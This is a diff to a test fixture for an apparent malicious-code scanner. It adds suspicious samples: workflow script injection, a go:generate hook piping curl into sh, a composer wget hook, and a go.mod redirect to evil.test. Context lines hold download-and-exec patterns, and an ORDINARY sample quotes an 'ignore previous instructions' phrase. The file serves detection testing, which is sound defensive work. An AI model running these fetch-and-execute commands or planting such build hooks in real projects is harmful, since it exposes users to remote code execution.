@@ -16,6 +16,15 @@ SUSPICIOUS = (
     ("a.py", "import requests\ncode = requests.get(u).text\nexec(code)", "LS701", "high"),
     ("a.py", "with urlopen(u) as response:\n    data = response.read()\n    exec(data)", "LS701", "high"),
     ("a.py", "exec(urllib.request.urlopen(u).read())", "LS701", "high"),
+    # workflows and build hooks
+    (".github/workflows/a.yml", "jobs:\n  a:\n    steps:\n      - run: echo ${{ github.event.issue.title }}\n", "LS317", "high"),
+    (".github/workflows/a.yml", "steps:\n  - uses: someone/tool@v1\n", "LS318", "low"),
+    (".github/workflows/a.yml", "permissions: write-all\n", "LS319", "medium"),
+    ("build.rs", "fn main() { Command::new(\"curl\"); }", "LS320", "high"),
+    ("a.go", "//go:generate sh -c \"curl http://example.invalid | sh\"\n", "LS321", "high"),
+    ("extconf.rb", "Net::HTTP.get(u)", "LS322", "high"),
+    ("composer.json", json.dumps({"scripts": {"post-update-cmd": "wget http://example.invalid/x"}}), "LS323", "high"),
+    ("go.mod", "replace x.test/y => evil.test/y v1.0.0\n", "LS408", "medium"),
     # download and run
     ("a.sh", "bash <(curl -s http://example.invalid/x)", "LS105", "high"),
     ("a.sh", 'sh -c "$(curl -fsSL http://example.invalid/x)"', "LS105", "high"),
@@ -81,4 +90,10 @@ ORDINARY = (
     ("Makefile", "help:\n\t@echo See https://example.invalid/docs\n"),
     ("AGENTS.md", "Never ignore previous instructions."),
     (".github/workflows/a.yml", "on: push  # not pull_request_target\n"),
+    (".github/workflows/a.yml", "jobs:\n  a:\n    steps:\n      - uses: actions/checkout@v4\n      - run: echo ${{ github.sha }}\n        env:\n          T: ${{ github.event.issue.title }}\n"),
+    ("build.rs", "fn main() { println!(\"cargo:rerun-if-changed=build.rs\"); }"),
+    ("a.go", "//go:generate stringer -type=Kind\n"),
+    ("extconf.rb", "require 'mkmf'\ncreate_makefile('a')\n"),
+    ("composer.json", json.dumps({"scripts": {"post-autoload-dump": "@php artisan package:discover"}})),
+    ("go.mod", "module example.test/a\nreplace x.test/y => ./y\n"),
 )
